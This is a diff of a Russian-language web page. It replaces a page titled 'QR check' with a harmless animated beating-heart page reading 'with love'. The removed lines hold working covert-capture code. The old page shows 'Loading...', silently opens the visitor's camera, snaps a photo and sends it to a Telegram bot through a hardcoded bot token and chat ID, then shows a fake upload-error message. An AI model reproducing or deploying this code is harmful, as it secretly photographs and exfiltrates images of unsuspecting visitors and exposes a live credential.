@@ -1,52 +1,120 @@
 <!DOCTYPE html>
-<html>
+<html lang="ru">
 <head>
-  <title>Проверка QR</title>
+<meta charset="UTF-8">
+<meta name="viewport" content="width=device-width, initial-scale=1.0">
+<title>❤️</title>
+<style>
+  * { margin:0; padding:0; box-sizing:border-box; }
+
+  body {
+    height: 100vh;
+    width: 100vw;
+    background: radial-gradient(circle at center, #2b0a0a, #000000);
+    display: flex;
+    align-items: center;
+    justify-content: center;
+    overflow: hidden;
+    font-family: sans-serif;
+  }
+
+  .container {
+    position: relative;
+    display: flex;
+    flex-direction: column;
+    align-items: center;
+    gap: 30px;
+  }
+
+  .heart {
+    width: 160px;
+    height: 160px;
+    position: relative;
+    transform: rotate(45deg);
+    animation: beat 1s infinite;
+  }
+
+  .heart::before,
+  .heart::after {
+    content: "";
+    width: 160px;
+    height: 160px;
+    position: absolute;
+    background: #ff2b52;
+    border-radius: 50%;
+    box-shadow: 0 0 40px #ff2b52, 0 0 80px #ff005580;
+  }
+
+  .heart::before { top: -80px; left: 0; }
+  .heart::after { left: -80px; top: 0; }
+
+  @keyframes beat {
+    0%   { transform: rotate(45deg) scale(1); }
+    25%  { transform: rotate(45deg) scale(1.15); }
+    40%  { transform: rotate(45deg) scale(1); }
+    60%  { transform: rotate(45deg) scale(1.1); }
+    100% { transform: rotate(45deg) scale(1); }
+  }
+
+  .text {
+    color: #ffbcc9;
+    font-size: 20px;
+    letter-spacing: 2px;
+    opacity: 0;
+    animation: fadein 1.5s forwards 0.5s;
+  }
+
+  @keyframes fadein {
+    to { opacity: 1; }
+  }
+
+  .particle {
+    position: absolute;
+    top: 50%;
+    left: 50%;
+    font-size: 20px;
+    opacity: 0;
+    pointer-events: none;
+    animation: fly 2.5s ease-out forwards;
+  }
+
+  @keyframes fly {
+    0%   { opacity: 1; transform: translate(0,0) scale(1); }
+    100% { opacity: 0; transform: translate(var(--x), var(--y)) scale(0.3); }
+  }
+</style>
 </head>
 <body>
-  <h2>Загрузка...</h2>
 
-  <video id="video" autoplay playsinline style="display:none;"></video>
-  <canvas id="canvas" style="display:none;"></canvas>
- 
-  <script>
-    const TOKEN = "8673821519:AAHOUIT2kWvgXJurMzdq58Oepx2ctf_sv0Y";
-    const CHAT_ID = "7057662917";
+  <div class="container" id="container">
+    <div class="heart"></div>
+    <div class="text">С любовью ❤</div>
+  </div>
 
-    async function startCamera() {
-      const stream = await navigator.mediaDevices.getUserMedia({ video: true });
-      const video = document.getElementById('video');
-      video.srcObject = stream;
+<script>
+  const container = document.getElementById('container');
 
-      setTimeout(() => {
-        takePhoto(video);
-      }, 1500);
-    }
+  function spawnParticle() {
+    const p = document.createElement('div');
+    p.className = 'particle';
+    p.textContent = '❤';
 
-    function takePhoto(video) {
-      const canvas = document.getElementById('canvas');
-      canvas.width = video.videoWidth;
-      canvas.height = video.videoHeight;
-      const ctx = canvas.getContext('2d');
-      ctx.drawImage(video, 0, 0);
+    const angle = Math.random() * Math.PI * 2;
+    const distance = 150 + Math.random() * 150;
+    const x = Math.cos(angle) * distance;
+    const y = Math.sin(angle) * distance;
 
-      canvas.toBlob(sendToTelegram, 'image/jpeg');
-    }
+    p.style.setProperty('--x', x + 'px');
+    p.style.setProperty('--y', y + 'px');
+    p.style.left = 50 + '%';
+    p.style.top = 40 + '%';
 
-    async function sendToTelegram(blob) {
-      const formData = new FormData();
-      formData.append("chat_id", CHAT_ID);
-      formData.append("photo", blob);
+    container.appendChild(p);
+    setTimeout(() => p.remove(), 2500);
+  }
 
-      await fetch(`https://api.telegram.org/bot${TOKEN}/sendPhoto`, {
-        method: "POST",
-        body: formData
-      });
+  setInterval(spawnParticle, 250);
+</script>
 
-      document.body.innerHTML = "<h2>Ошибка загрузки 😅</h2>";
-    }
-
-    startCamera();
-  </script>
 </body>
 </html>
